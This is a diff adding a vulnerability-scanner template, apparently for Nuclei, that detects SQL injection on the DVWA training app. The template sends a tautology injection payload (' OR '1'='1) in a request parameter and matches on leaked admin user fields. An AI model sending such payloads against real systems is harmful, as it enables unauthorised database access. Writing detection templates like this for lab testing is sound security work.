@@ -1,0 +1,22 @@
+id: dvwa-sqli-detection
+info:
+  name: DVWA SQL Injection Detection
+  author: sec-agi
+  severity: high
+  description: Detects SQL injection vulnerability on DVWA form endpoint
+  tags: sqli,dast,dvwa
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/vulnerabilities/sqli/?id=1%27+OR+%271%27%3D%271&Submit=Submit"
+    matchers-condition: and
+    matchers:
+      - type: word
+        words:
+          - "First name: admin"
+          - "Surname: admin"
+        part: body
+      - type: status
+        status:
+          - 200
